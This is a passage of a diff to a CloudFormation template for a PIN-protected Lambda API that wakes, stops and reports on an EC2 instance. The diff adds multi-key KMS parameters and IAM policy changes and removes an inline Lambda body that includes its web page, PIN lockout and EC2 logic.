@@ -8,7 +8,7 @@ Metadata:
         Parameters: [InstanceId, WakePin, SshUser, NotificationEmail]
       - Label: {default: Advanced (all optional)}
         Parameters: [WorkHoursStart, WarnMinutes, StopMinutes, BackupAlarmHours, EnableSessionManager,
-                     InstanceRoleName, EbsKmsKeyArn]
+                     InstanceRoleName, EbsKmsKeyArn, EbsKmsKeyArns]
 
 Parameters:
   InstanceId:
@@ -22,8 +22,13 @@ Parameters:
   EbsKmsKeyArn:
     Type: String
     Default: ""
-    AllowedPattern: "^$|^arn:aws[a-z-]*:kms:[a-z0-9-]+:\\d{12}:key/[0-9a-f-]+$"
-    Description: Optional customer-managed KMS key for the instance's EBS volumes.
+    AllowedPattern: "^$|^arn:aws[a-z-]*:kms:[a-z0-9-]+:[0-9]{12}:key/([0-9a-f-]+|mrk-[0-9a-f]{32})$"
+    Description: Optional customer-managed EBS key ARN. Retain this value when updating an existing stack.
+  EbsKmsKeyArns:
+    Type: String
+    Default: ""
+    AllowedPattern: '^(arn:aws[a-z-]*:kms:[a-z0-9-]+:[0-9]{12}:key/([0-9a-f]{8}(-[0-9a-f]{4}){3}-[0-9a-f]{12}|mrk-[0-9a-f]{32})(,(?=arn:)|$))*$'
+    Description: Optional comma-separated customer-managed EBS key ARNs without spaces, in addition to EbsKmsKeyArn.
   SshUser:
     Type: String
     AllowedPattern: "^[a-z_][a-z0-9_-]{0,31}$"
@@ -89,6 +94,9 @@ Conditions:
   AlarmEnabled: !Not [!Equals [!Ref BackupAlarmHours, "0"]]
   CreateAlarm: !And [!Condition AlarmEnabled, !Condition HasEmail]
   HasKmsKey: !Not [!Equals [!Ref EbsKmsKeyArn, ""]]
+  HasExtraKmsKeys: !Not [!Equals [!Ref EbsKmsKeyArns, ""]]
+  HasKmsKeys: !Or [!Condition HasKmsKey, !Condition HasExtraKmsKeys]
+  JoinKmsKeys: !And [!Condition HasKmsKey, !Condition HasExtraKmsKeys]
 
 Resources:
   # Idle warning email
@@ -211,17 +219,20 @@ Resources:
                 Action: [logs:CreateLogStream, logs:PutLogEvents]
                 Resource: !GetAtt WakeLogGroup.Arn
               - Effect: Allow
-                Action: [dynamodb:GetItem, dynamodb:UpdateItem, dynamodb:DeleteItem]
+                Action: [dynamodb:GetItem, dynamodb:PutItem, dynamodb:DeleteItem]
                 Resource: !GetAtt WakeLockTable.Arn
               - !If
-                - HasKmsKey
-                - Sid: StartWithEncryptedVolumes
-                  Effect: Allow
-                  Action: [kms:CreateGrant, kms:DescribeKey]
-                  Resource: !Ref EbsKmsKeyArn
-                  Condition:
-                    Bool:
-                      kms:GrantIsForAWSResource: true
+                - HasKmsKeys
+                - Effect: Allow
+                  Action: kms:DescribeKey
+                  Resource: !Split [",", !Join ["", [!Ref EbsKmsKeyArn, !If [JoinKmsKeys, ",", ""], !Ref EbsKmsKeyArns]]]
+                - !Ref AWS::NoValue
+              - !If
+                - HasKmsKeys
+                - Effect: Allow
+                  Action: kms:CreateGrant
+                  Resource: !Split [",", !Join ["", [!Ref EbsKmsKeyArn, !If [JoinKmsKeys, ",", ""], !Ref EbsKmsKeyArns]]]
+                  Condition: {Bool: {kms:GrantIsForAWSResource: "true"}}
                 - !Ref AWS::NoValue
 
   WakeFunction:
@@ -246,714 +257,152 @@ Resources:
       Code:
         # Keep identical to wake_ec2.py. test_workflow.py checks this.
         ZipFile: |
-          """Lambda Function URL for the PIN-protected EC2 wake, stop and status API."""
-
+          # Generated from wake_ec2.py by sync_template.py.
           import base64
-          import hmac
-          import json
-          import os
-          import time
-          import urllib.parse
-
-          import boto3
-          from botocore.config import Config
-          from botocore.exceptions import BotoCoreError, ClientError
-
-          ec2 = boto3.client("ec2")
-          ddb = boto3.client("dynamodb")
-          ssm = boto3.client("ssm", config=Config(connect_timeout=2, read_timeout=2,
-                                                  retries={"total_max_attempts": 1}))
-
-          POLL_SECONDS = 4
-          MAX_WAIT_SECONDS = 150
-          TEXT_WAKE_WAIT = 120
-          UPTIME_WAIT_SECONDS = 8
-          ENDED = {"shutting-down", "terminated"}
-
-          HEADERS = {
-              "cache-control": "no-store",
-              "referrer-policy": "no-referrer",
-              "x-content-type-options": "nosniff",
-              "x-frame-options": "DENY",
-          }
-
-          HELP = """EC2 wake API
-
-          Wake and wait until ready (prints progress, IP and SSH command):
-            curl -d pin=YOUR_PIN -d action=wake <WAKE_URL>
-
-          Status only:
-            curl -d pin=YOUR_PIN <WAKE_URL>
-
-          GET with Accept: application/json lists the JSON actions, including stop.
-          Options: wait=0-150 seconds (text wake default 120), format=text|json.
-          One-tap bookmark: <WAKE_URL>#YOUR_PIN
-          """
-
-          INSTANCE_FIELDS = ["state", "ready", "publicIp", "privateIp", "sshUser", "ssh"]
-          API = {
-              "request": {"method": "POST", "contentType": "application/json", "required": ["pin"],
-                          "defaultAction": "status"},
-              "actions": {
-                  "status": {"response": INSTANCE_FIELDS + ["uptimeSeconds"]},
-                  "wake": {"optional": {"wait": "0 to 150 seconds"}, "response": INSTANCE_FIELDS + ["progress", "message"]},
-                  "stop": {"required": {"confirm": True}, "response": ["state", "ready", "message"]},
-              },
-              "errors": ["error", "retryAfterSeconds"],
-          }
-
-          PAGE = """<!doctype html>
-          <html lang="en">
-          <head>
-          <meta charset="utf-8">
-          <meta name="viewport" content="width=device-width, initial-scale=1">
-          <title>Wake EC2</title>
-          <style>
-          :root {
-            color-scheme: light dark;
-            --bg: #edf1f7; --surface: #ffffff; --panel: #f2f5fb; --tile: #ffffff;
-            --text: #18223b; --muted: #52617a; --line: #d9e1ef; --field-line: #8291aa;
-            --accent: #344bdf; --accent-hover: #293bbc; --on-accent: #ffffff;
-            --ok: #0c684f; --ok-bg: #d5f3e8; --warn: #86500b; --warn-bg: #ffedcb;
-            --bad: #a7234b; --bad-bg: #fce3ec;
-          }
-          @media (prefers-color-scheme: dark) {
-            :root {
-              --bg: #111725; --surface: #1c2437; --panel: #172031; --tile: #202a40;
-              --text: #f3f5ff; --muted: #b5c2dc; --line: #37435b; --field-line: #8492af;
-              --accent: #a9b4ff; --accent-hover: #c3caff; --on-accent: #151d43;
-              --ok: #94f1d1; --ok-bg: #183d37; --warn: #ffd58f; --warn-bg: #442f1e;
-              --bad: #ffb6cb; --bad-bg: #482337;
-            }
-          }
-          * { box-sizing: border-box; }
-          [hidden] { display: none !important; }
-          body { margin: 0; color: var(--text); background: var(--bg);
-            font: 16px/1.55 system-ui, -apple-system, "Segoe UI", sans-serif; }
-          main { width: min(100% - 32px, 896px); margin: clamp(24px, 8vh, 92px) auto; }
-          .shell { overflow: hidden; border: 1px solid var(--line); border-radius: 24px;
-            background: var(--surface); box-shadow: 0 24px 64px #16254920; }
-          .hero { position: relative; overflow: hidden; padding: clamp(24px, 5vw, 44px);
-            color: #ffffff; background: linear-gradient(125deg, #171c43, #2d398f 65%, #364eac); }
-          .hero::after { content: ""; position: absolute; right: -90px; top: -205px; width: 400px; height: 400px;
-            border: 1px solid #ffffff32; border-radius: 50%; box-shadow: 0 0 0 30px #ffffff0e, 0 0 0 60px #ffffff09;
-            pointer-events: none; }
-          h1, h2, p { margin: 0; }
-          h1 { position: relative; z-index: 1; font-size: clamp(2.25rem, 6vw, 3.5rem);
-            line-height: 1.08; letter-spacing: -.04em; }
-          .hero p { position: relative; z-index: 1; margin-top: 10px; color: #e0e7ff; }
-          h2 { font-size: 1.2rem; letter-spacing: -.015em; }
-          .workspace { display: grid; grid-template-columns: minmax(0, .9fr) minmax(0, 1.1fr); }
-          form, .status-panel { min-width: 0; padding: clamp(22px, 4vw, 34px); }
-          .field-label { display: block; font-weight: 650; margin-bottom: 7px; }
-          .pin-field { position: relative; }
-          #pin { width: 100%; min-height: 50px; padding: 10px 54px 10px 14px; font: inherit; color: inherit;
-            background: var(--surface); border: 1px solid var(--field-line); border-radius: 10px; }
-          #pin-toggle { position: absolute; inset-inline-end: 6px; top: 6px; width: 38px; min-height: 38px;
-            padding: 0; color: var(--muted); background: transparent; font-size: 1.25rem; }
-          #pin-toggle:hover, #pin-toggle[aria-pressed=true] { background: var(--panel); color: var(--text); }
-          .remember { display: flex; align-items: center; gap: 10px; min-height: 44px;
-            margin: 5px 0 12px; color: var(--muted); font-size: .9375rem; cursor: pointer; }
-          .remember input { width: 17px; height: 17px; margin: 0; accent-color: var(--accent); }
-          .actions { display: flex; flex-wrap: wrap; gap: 10px; }
-          button { min-height: 46px; padding: 9px 14px; font: inherit; font-weight: 650; border-radius: 10px;
-            cursor: pointer; border: 1px solid transparent; background: var(--accent); color: var(--on-accent); }
-          .actions button { flex: 1 0 auto; white-space: nowrap; }
-          button:hover { background: var(--accent-hover); }
-          button.secondary { color: var(--text); background: var(--surface); border-color: var(--field-line); }
-          button.secondary:hover { background: var(--panel); }
-          button:disabled { opacity: .65; cursor: wait; }
-          :is(button, input):focus-visible { outline: 3px solid var(--accent); outline-offset: 3px; }
-          .status-panel { background: var(--panel); border-inline-start: 1px solid var(--line); }
-          .status-panel h2 { margin-bottom: 14px; }
-          .placeholder, .message, .progress { color: var(--muted); }
-          .state { display: inline-flex; align-items: center; gap: 8px; padding: 4px 11px; border-radius: 20px;
-            background: var(--tile); color: var(--muted); border: 1px solid var(--line); font-weight: 700; }
-          .state::before { content: ""; width: 8px; height: 8px; border-radius: 50%; background: currentColor; }
-          .state.running { color: var(--ok); background: var(--ok-bg); border-color: transparent; }
-          .state.pending, .state.stopping { color: var(--warn); background: var(--warn-bg); border-color: transparent; }
-          .state.error { color: var(--bad); background: var(--bad-bg); border-color: transparent; }
-          .message { margin-top: 10px; overflow-wrap: anywhere; }
-          .facts { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 8px; margin: 14px 0 0; }
-          .facts > div, .connection { padding: 12px; min-width: 0; border: 1px solid var(--line);
-            border-radius: 11px; background: var(--tile); }
-          dt, .connection-label { font-size: .8125rem; font-weight: 650; color: var(--muted); }
-          dd { margin: 3px 0 0; font-weight: 650; font-variant-numeric: tabular-nums; overflow-wrap: anywhere; }
-          .connection { margin-top: 12px; }
-          .connection-header { display: flex; align-items: center; justify-content: space-between; gap: 8px; }
-          .connection button { min-height: 32px; padding: 3px 8px; font-size: .8125rem; white-space: nowrap; }
-          .status-controls { display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between; gap: 8px; }
-          button.stop { min-height: 36px; padding: 4px 10px; font-size: .875rem; color: var(--bad);
-            background: var(--tile); border-color: currentColor; }
-          button.stop:hover { background: var(--bad-bg); }
-          code { display: block; margin-top: 6px; overflow-wrap: anywhere; font-size: .875rem; }
-          .progress { margin-top: 12px; font-size: .875rem; }
-          summary { cursor: pointer; }
-          ol { margin: 6px 0 0; padding-left: 23px; }
-          @media (max-width: 640px) {
-            .workspace { grid-template-columns: minmax(0, 1fr); }
-            .status-panel { border-inline-start: 0; border-top: 1px solid var(--line); }
-          }
-          @media (max-width: 360px) {
-            .facts { grid-template-columns: minmax(0, 1fr); }
-          }
-          </style>
-          </head>
-          <body>
-          <main>
-          <div class="shell">
-          <header class="hero">
-          <h1>Wake EC2</h1>
-          <p>Start your instance or check whether it’s running.</p>
-          </header>
-          <div class="workspace">
-          <form id="form">
-          <label class="field-label" for="pin">Access PIN</label>
-          <div class="pin-field">
-          <input id="pin" type="password" autocomplete="current-password" autocapitalize="off" spellcheck="false" required>
-          <button id="pin-toggle" type="button" aria-label="Show PIN" aria-controls="pin" aria-pressed="false">&#128065;&#65038;</button>
-          </div>
-          <label class="remember"><input id="remember" type="checkbox"> Remember PIN on this device</label>
-          <div class="actions">
-          <button id="wake" type="submit">Wake</button>
-          <button id="status" type="button" class="secondary">Check status</button>
-          </div>
-          </form>
-          <section class="status-panel" aria-labelledby="status-heading">
-          <h2 id="status-heading">Instance status</h2>
-          <p id="placeholder" class="placeholder">Enter your PIN and select Check status to see instance details.</p>
-          <div>
-          <div class="status-controls">
-          <div role="status"><p id="state" class="state" hidden></p></div>
-          <button id="stop" type="button" class="stop" hidden>Stop instance</button>
-          </div>
-          <p id="detail" class="message" aria-live="polite" hidden></p>
-          <dl id="facts" class="facts" hidden>
-          <div id="uptime-row" hidden><dt>Uptime</dt><dd id="uptime"></dd></div>
-          <div id="ip-row" hidden><dt>IP address</dt><dd id="ip"></dd></div>
-          </dl>
-          <div id="connection" class="connection" hidden>
-          <div class="connection-header">
-          <p class="connection-label">SSH command</p>
-          <button id="copy" type="button" class="secondary" aria-label="Copy SSH command" hidden>Copy</button>
-          </div>
-          <code id="ssh"></code>
-          </div>
-          <details id="progress" class="progress" hidden>
-          <summary>Wake progress</summary>
-          <ol id="log"></ol>
-          </details>
-          </div>
-          </section>
-          </div>
-          </div>
-          </main>
-          <script>
-          const $ = (id) => document.getElementById(id);
-          const states = {
-            pending: "Starting", running: "Running", stopping: "Stopping", stopped: "Stopped",
-            "shutting-down": "Shutting down", terminated: "Terminated", checking: "Checking status",
-            requesting: "Sending wake request", stoppingRequest: "Sending stop request", error: "Request failed",
-          };
-          let timer = null, began = 0, lastState = "";
-          try { const saved = localStorage.getItem("wakePin"); if (saved) { $("pin").value = saved; $("remember").checked = true; } } catch (e) {}
-
-          function note(text) {
-            const item = document.createElement("li");
-            item.textContent = Math.round((Date.now() - began) / 1000) + "s " + text;
-            $("log").appendChild(item);
-          }
-
-          function formatUptime(seconds) {
-            return [[86400, "d"], [3600, "h"], [60, "m"], [1, "s"]].flatMap(([unit, suffix]) => {
-              const part = Math.floor(seconds / unit);
-              seconds %= unit;
-              return part ? [part + suffix] : [];
-            }).join(" ") || "0s";
-          }
-
-          function show(data, failed = false, waking = false) {
-            const state = failed ? "error" : data.state;
-            $("placeholder").hidden = true;
-            $("state").hidden = false;
-            $("state").textContent = states[state] || "Unknown state";
-            $("state").className = "state " + state;
-            $("stop").hidden = state !== "running";
-            $("detail").textContent = failed ? (data.error || "Try again.") : (data.message || "");
-            $("detail").hidden = !$("detail").textContent;
-
-            const ip = !failed && (data.publicIp || data.privateIp);
-            const hasUptime = state === "running" && data.uptimeSeconds !== undefined;
-            $("facts").hidden = !ip && !hasUptime;
-            $("ip-row").hidden = !ip;
-            $("ip").textContent = ip || "";
-            $("uptime-row").hidden = !hasUptime;
-            $("uptime").textContent = Number.isInteger(data.uptimeSeconds)
-              ? formatUptime(data.uptimeSeconds) : "Unavailable";
-
-            const ssh = !failed && data.ready && data.ssh;
-            $("connection").hidden = !ssh;
-            $("ssh").textContent = ssh || "";
-            $("copy").textContent = "Copy";
-            if (waking && !failed && state !== lastState) {
-              note(states[state] || "Unknown state");
-              lastState = state;
-              $("progress").hidden = false;
-            }
-          }
-
-          async function call(action) {
-            const pin = $("pin").value.trim();
-            try {
-              if ($("remember").checked) localStorage.setItem("wakePin", pin); else localStorage.removeItem("wakePin");
-            } catch (e) {}
-            const response = await fetch(location.pathname, {
-              method: "POST", headers: { "content-type": "application/json", "accept": "application/json" },
-              body: JSON.stringify({ action, pin, wait: 0, ...(action === "stop" ? { confirm: true } : {}) }),
-            });
-            let data = {};
-            try { data = await response.json(); } catch (e) { data = { error: "Unexpected response" }; }
-            // Wake and stop can return 409 along with an instance state during a transition.
-            const failed = (!response.ok && response.status !== 409) || typeof data.state !== "string";
-            show(data, failed, action === "wake");
-            return failed ? null : data;
-          }
-
-          async function run(action, attempt = 0) {
-            clearTimeout(timer);
-            if (!$("pin").value.trim()) {
-              $("pin").value = "";
-              $("pin").reportValidity();
-              return;
-            }
-            if (attempt === 0) {
-              began = Date.now();
-              lastState = "";
-              $("log").textContent = "";
-              $("progress").hidden = true;
-              $("progress").open = false;
-              const startingState = { status: "checking", wake: "requesting", stop: "stoppingRequest" };
-              show({ state: startingState[action] });
-            }
-            $("wake").disabled = $("status").disabled = true;
-            try {
-              const data = await call(action);
-              if (data && action === "wake" && !data.ready && attempt < 60
-                  && data.state !== "terminated" && data.state !== "shutting-down") {
-                timer = setTimeout(() => run("wake", attempt + 1), 5000);
-              } else if (data && data.ready && action === "wake") {
-                note("Ready");
-              }
-            } catch (e) {
-              show({ error: "Network error. Try again." }, true);
-            } finally {
-              $("wake").disabled = $("status").disabled = false;
-            }
-          }
-
-          $("form").addEventListener("submit", (event) => { event.preventDefault(); run("wake"); });
-          $("pin-toggle").addEventListener("click", (event) => {
-            const showPin = $("pin").type === "password";
-            $("pin").type = showPin ? "text" : "password";
-            event.currentTarget.setAttribute("aria-pressed", String(showPin));
-          });
-          $("status").addEventListener("click", () => run("status"));
-          $("stop").addEventListener("click", () => {
-            if (window.confirm("Stop this instance now? This will disconnect users and interrupt running work.")) run("stop");
-          });
-          if (navigator.clipboard) {
-            $("copy").hidden = false;
-            $("copy").addEventListener("click", async () => {
-              try {
-                await navigator.clipboard.writeText($("ssh").textContent);
-                $("copy").textContent = "Copied";
-              } catch (e) {
-                $("copy").textContent = "Copy manually";
-                const range = document.createRange();
-                range.selectNodeContents($("ssh"));
-                const selection = window.getSelection();
-                selection.removeAllRanges();
-                selection.addRange(range);
-              }
-            });
-          }
-
-          // One-tap bookmark: https://.../#YOUR_PIN wakes at once. The part after # is never sent to AWS.
-          if (location.hash.length > 1) {
-            let pin = "";
-            try { pin = decodeURIComponent(location.hash.slice(1)); } catch (e) {}
-            history.replaceState(null, "", location.pathname + location.search);
-            if (pin) { $("pin").value = pin; $("remember").checked = true; run("wake"); }
-          }
-          </script>
-          </body>
-          </html>
-          """
-
-
-          # Requests and replies -----------------------------------------------------
-
-          def lowered(headers):
-              return {name.lower(): value for name, value in (headers or {}).items()}
-
-
-          def read_request(event):
-              """Return a dict of request fields from a JSON or form body."""
-              body = event.get("body") or ""
-              if event.get("isBase64Encoded"):
-                  # Function URLs hand over form bodies (curl -d) base64-encoded.
-                  body = base64.b64decode(body).decode("utf-8")
-              headers = lowered(event.get("headers"))
-              kind = headers.get("content-type", "")
-              if "json" in kind or body.lstrip().startswith("{"):
-                  fields = json.loads(body) if body.strip() else {}
-                  if not isinstance(fields, dict):
-                      raise ValueError("JSON object expected")
-                  fields.setdefault("_body", "json")
-              else:
-                  fields = {name: values[-1] for name, values in urllib.parse.parse_qs(body).items()}
-                  fields["_body"] = "form"
-              fields["pin"] = str(fields.get("pin") or "").strip()[:128]
-              return fields, headers
-
-
-          def wants_text(fields, headers):
-              chosen = str(fields.get("format", "")).lower()
-              if chosen in {"text", "json"}:
-                  return chosen == "text"
-              accept = headers.get("accept", "")
-              if "application/json" in accept:
-                  return False
-              if "text/plain" in accept:
-                  return True
-              return fields.get("_body") == "form"
-
-
-          def as_text(data):
-              if "error" in data:
-                  return f"error: {data['error']}\n"
-              lines = [f"state: {data['state']}", f"ready: {'yes' if data.get('ready') else 'no'}"]
-              if "uptimeSeconds" in data:
-                  uptime = data["uptimeSeconds"]
-                  lines.append(f"uptime_seconds: {uptime if uptime is not None else 'unavailable'}")
-              for label, name in (("message", "message"), ("public_ip", "publicIp"),
-                                  ("private_ip", "privateIp"), ("ssh", "ssh")):
-                  if data.get(name):
-                      lines.append(f"{label}: {data[name]}")
-              if data.get("progress"):
-                  lines.append("progress:")
-                  lines += [f"  {step['seconds']:>3}s  {step['event']}" for step in data["progress"]]
-              return "\n".join(lines) + "\n"
-
-
-          def reply(status, data, text=False, extra=None):
-              kind = "text/plain; charset=utf-8" if text else "application/json"
-              return {"statusCode": status, "body": as_text(data) if text else json.dumps(data),
-                      "headers": {**HEADERS, **(extra or {}), "content-type": kind}}
-
-
-          def plural(count, word):
-              if count == 1:
-                  return f"{count} {word}"
-              return f"{count} {word[:-1]}ies" if word.endswith("y") else f"{count} {word}s"
-
-
-          def page():
-              csp = ("default-src 'none'; script-src 'unsafe-inline'; style-src 'unsafe-inline'; "
-                     "connect-src 'self'; form-action 'none'; base-uri 'none'; frame-ancestors 'none'")
-              return {"statusCode": 200, "body": PAGE, "headers": {
-                  **HEADERS, "content-type": "text/html; charset=utf-8", "content-security-policy": csp}}
-
-
-          def help_text():
-              return {"statusCode": 200, "body": HELP,
-                      "headers": {**HEADERS, "content-type": "text/plain; charset=utf-8"}}
-
-
-          def pin_matches(pin):
-              expected = os.environ.get("WAKE_PIN", "")
-              if not expected or not pin:
-                  return False
-              return hmac.compare_digest(str(pin).encode("utf-8"), expected.encode("utf-8"))
-
-
-          # Lockout: limit repeated PIN guesses ---------------------------------------
-
-          LOCK_KEY = {"id": {"S": "wake"}}
-
-
-          def lock_settings():
-              tries = int(os.environ.get("MAX_WRONG_TRIES", "5"))
-              seconds = int(os.environ.get("LOCK_MINUTES", "15")) * 60
-              return tries, seconds
-
-
-          def check_lock():
-              """Return (seconds left on a lock, wrong tries so far). Raises if the store fails."""
-              table = os.environ.get("LOCK_TABLE")
-              if not table:
-                  return 0, 0
-              item = ddb.get_item(TableName=table, Key=LOCK_KEY, ConsistentRead=True).get("Item", {})
-              until = int(item.get("until", {}).get("N", "0"))
-              fails = int(item.get("fails", {}).get("N", "0"))
-              return max(0, until - int(time.time())), fails
-
-
-          def count_attempt():
-              """Count one PIN attempt BEFORE it is checked, atomically. Return how many have been used in this window.
-
-              Counting first means a burst of parallel guesses cannot all slip past the lock: at most the allowed
-              number of them ever reach the comparison. Raises if the store fails (the caller then refuses)."""
-              table = os.environ.get("LOCK_TABLE")
-              if not table:
-                  return 0
-              _, seconds = lock_settings()
-              now = int(time.time())
-              try:   # an expired window is restarted by ONE request: the condition lets only the first of a burst do it
-                  ddb.update_item(
-                      TableName=table, Key=LOCK_KEY,
-                      UpdateExpression="SET #f = :one, #s = :now, #e = :exp",
-                      ConditionExpression="attribute_exists(#s) AND #s < :cutoff",
-                      ExpressionAttributeNames={"#f": "fails", "#s": "since", "#e": "expires"},
-                      ExpressionAttributeValues={":one": {"N": "1"}, ":now": {"N": str(now)},
-                                                 ":exp": {"N": str(now + 86400)}, ":cutoff": {"N": str(now - seconds)}})
-                  return 1
-              except ClientError as error:
-                  if error.response.get("Error", {}).get("Code") != "ConditionalCheckFailedException":
-                      raise
-              attrs = ddb.update_item(
-                  TableName=table, Key=LOCK_KEY, ReturnValues="ALL_NEW",
-                  UpdateExpression="ADD #f :one SET #s = if_not_exists(#s, :now), #e = :exp",
-                  ExpressionAttributeNames={"#f": "fails", "#s": "since", "#e": "expires"},
-                  ExpressionAttributeValues={":one": {"N": "1"}, ":now": {"N": str(now)}, ":exp": {"N": str(now + 86400)}},
-              )["Attributes"]
-              return int(attrs["fails"]["N"])
-
-
-          def set_lock():
-              """Lock the page for the lock time. Return the seconds."""
-              _, seconds = lock_settings()
-              now = int(time.time())
-              ddb.update_item(
-                  TableName=os.environ["LOCK_TABLE"], Key=LOCK_KEY,
-                  UpdateExpression="SET #u = :until, #e = :exp",   # the count stays, so late parallel guesses are still refused
-                  ExpressionAttributeNames={"#u": "until", "#e": "expires"},
-                  ExpressionAttributeValues={":until": {"N": str(now + seconds)}, ":exp": {"N": str(now + seconds + 86400)}})
-              return seconds
-
-
-          def clear_failures():
-              ddb.delete_item(TableName=os.environ["LOCK_TABLE"], Key=LOCK_KEY)
-
-
-          def locked_reply(seconds, text):
-              minutes = max(1, -(-seconds // 60))
-              return reply(429, {"error": f"Too many wrong PIN tries. Try again in {plural(minutes, 'minute')}.",
-                                 "retryAfterSeconds": seconds}, text, {"retry-after": str(seconds)})
-
-
-          def wait_seconds(fields, text, action, context):
-              raw = fields.get("wait")
-              if raw in (None, ""):
-                  seconds = TEXT_WAKE_WAIT if text and action == "wake" else 0
-              elif str(raw).lower() in {"yes", "true"}:
-                  seconds = MAX_WAIT_SECONDS
-              else:
-                  seconds = int(float(raw))
-              seconds = max(0, min(seconds, MAX_WAIT_SECONDS))
-              if context is not None:
-                  seconds = min(seconds, max(0, context.get_remaining_time_in_millis() // 1000 - 10))
-              return seconds
-
-
-          # EC2 --------------------------------------------------------------------
-
-          def describe(instance_id):
-              return ec2.describe_instances(InstanceIds=[instance_id])["Reservations"][0]["Instances"][0]
-
-
-          def guest_uptime(instance_id):
-              """Read elapsed whole seconds since boot from this guest via the stack's fixed SSM document."""
-              document = os.environ.get("UPTIME_DOCUMENT")
-              if not document:
-                  return None
-              deadline = time.monotonic() + UPTIME_WAIT_SECONDS
-              try:
-                  response = ssm.send_command(InstanceIds=[instance_id], DocumentName=document, TimeoutSeconds=30)
-                  command_id = response["Command"]["CommandId"]
-                  while time.monotonic() < deadline:
-                      try:
-                          result = ssm.get_command_invocation(CommandId=command_id, InstanceId=instance_id)
-                      except ClientError as error:
-                          if error.response["Error"]["Code"] != "InvocationDoesNotExist":
-                              raise
-                      else:
-                          status = result["Status"]
-                          if status == "Success":
-                              seconds = int(float(result["StandardOutputContent"].split()[0]))
-                              return seconds if seconds >= 0 else None
-                          if status not in {"Pending", "InProgress", "Delayed"}:
-                              print(f"Uptime command ended with status {status}")
-                              return None
-                      time.sleep(0.5)
-              except (BotoCoreError, ClientError, KeyError, IndexError, ValueError, OverflowError) as error:
-                  reason = error.response["Error"]["Code"] if isinstance(error, ClientError) else type(error).__name__
-                  print(f"Uptime unavailable ({reason})")
-                  return None
-              print("Uptime command did not respond in time")
-              return None
-
-
-          def summary(instance, state):
-              public, private = instance.get("PublicIpAddress"), instance.get("PrivateIpAddress")
-              address = public or private
-              ready = state == "running" and bool(address)
-              data = {"state": state, "ready": ready, "publicIp": public, "privateIp": private,
-                      "sshUser": os.environ["SSH_USER"]}
-              if ready:
-                  data["ssh"] = f"ssh {data['sshUser']}@{address}"
-              return data
-
-
-          def wake(instance_id, budget):
-              """Start the instance if needed and wait up to budget seconds until it is ready."""
-              began = time.monotonic()
-              progress, last, started = [], None, False
-
-              def note(event):
-                  progress.append({"seconds": int(time.monotonic() - began), "event": event})
-
-              while True:
-                  instance = describe(instance_id)
-                  state = instance["State"]["Name"]
-                  if state != last:
-                      note(state)
-                      last = state
-                  if state == "stopped" and not started:
-                      try:
-                          result = ec2.start_instances(InstanceIds=[instance_id])
-                          started = True
-                          state = last = result["StartingInstances"][0]["CurrentState"]["Name"]
-                          note(f"start requested, now {state}")
-                      except ClientError as error:
-                          if error.response["Error"]["Code"] != "IncorrectInstanceState":
-                              raise
-                          note("state changed during start, retrying")
-                  data = summary(instance, state)
-                  if data["ready"] or state in ENDED:
-                      break
-                  if time.monotonic() - began + POLL_SECONDS > budget:
-                      break
-                  time.sleep(POLL_SECONDS)
-              if data["ready"]:
-                  note("ready")
-              elif state == "stopping":
-                  data["message"] = "The instance is still stopping. It will start once stopped; retry."
-              elif state not in ENDED:
-                  data["message"] = "Starting. This usually takes under a minute."
-              return {**data, "progress": progress}
-
-
-          def stop(instance_id, text):
-              state = describe(instance_id)["State"]["Name"]
-              if state == "running":
-                  try:
-                      result = ec2.stop_instances(InstanceIds=[instance_id])
-                      state = result["StoppingInstances"][0]["CurrentState"]["Name"]
-                  except ClientError as error:
-                      code = error.response["Error"]["Code"]
-                      if code == "IncorrectInstanceState":
-                          state = describe(instance_id)["State"]["Name"]
-                      else:
-                          print(f"Stop request failed ({code})")
-                          return reply(502, {"error": "AWS rejected the stop request. Check the instance in the EC2 console."}, text)
-              if state == "stopping":
-                  status, message = 202, "The instance is stopping. Check status to see when it has stopped."
-              elif state == "stopped":
-                  status, message = 200, "The instance is stopped."
-              else:
-                  status, message = 409, "The instance can only be stopped while it is running. Check status and try again."
-              return reply(status, {"state": state, "ready": False, "message": message}, text)
-
-
-          def lambda_handler(event, context):
-              method = event.get("requestContext", {}).get("http", {}).get("method")
-              headers = lowered(event.get("headers"))
-              if method == "GET":
-                  accept = headers.get("accept", "")
-                  if "text/html" in accept:
-                      return page()
-                  return reply(200, API) if "application/json" in accept else help_text()
-              if method != "POST":
-                  return reply(405, {"error": "Use GET for the page or POST for the API"})
-              try:
-                  fields, headers = read_request(event)
-              except (ValueError, UnicodeDecodeError):
-                  return reply(400, {"error": "Send a JSON or form body"})
-              text = wants_text(fields, headers)
-              try:
-                  locked, _ = check_lock()
-              except Exception as error:  # fail closed: without the counter, nobody may guess
-                  print(f"Lock check failed: {error}")
-                  return reply(503, {"error": "Temporarily unavailable. Start the instance from the EC2 console."}, text)
-              if locked:
-                  print("Rejected request: page is locked after wrong PINs")
-                  return locked_reply(locked, text)
-              tries = lock_settings()[0]
-              try:
-                  used = count_attempt()   # counted first, so parallel guesses cannot all get through
-                  if used > tries:
-                      print("Rejected request: too many tries in this window")
-                      return locked_reply(set_lock(), text)
-              except Exception as error:  # fail closed: if tries cannot be counted, nobody may guess
-                  print(f"Could not count the PIN try: {error}")
-                  return reply(503, {"error": "Temporarily unavailable. Start the instance from the EC2 console."}, text)
-              if not pin_matches(fields["pin"]):
-                  print("Rejected request: wrong PIN")
-                  if used and used >= tries:
-                      try:
-                          return locked_reply(set_lock(), text)
-                      except Exception as error:
-                          print(f"Could not lock the page: {error}")
-                  message = "Wrong PIN"
-                  if used:
-                      message += f". {plural(tries - used, 'try')} left before a {lock_settings()[1] // 60}-minute lock."
-                  return reply(403, {"error": message}, text)
-              if used:
-                  try:
-                      clear_failures()
-                  except Exception as error:
-                      print(f"Could not reset the wrong PIN count: {error}")
-              action = str(fields.get("action", "status")).lower()
-              if action not in {"status", "wake", "stop"}:
-                  return reply(400, {"error": "action must be status, wake or stop"}, text)
-              instance_id = os.environ["INSTANCE_ID"]
-              if action == "stop":
-                  if fields.get("confirm") is not True:
-                      return reply(400, {"error": "Confirm the stop with a JSON field named confirm set to true."}, text)
-                  return stop(instance_id, text)
-              try:
-                  budget = wait_seconds(fields, text, action, context)
-              except (ValueError, OverflowError):
-                  return reply(400, {"error": "wait must be a number of seconds"}, text)
-
-              if action == "status":
-                  instance = describe(instance_id)
-                  data = summary(instance, instance["State"]["Name"])
-                  if data["state"] == "running":
-                      data["uptimeSeconds"] = guest_uptime(instance_id)
-                  print(f"status: {data['state']}")
-                  return reply(200, data, text)
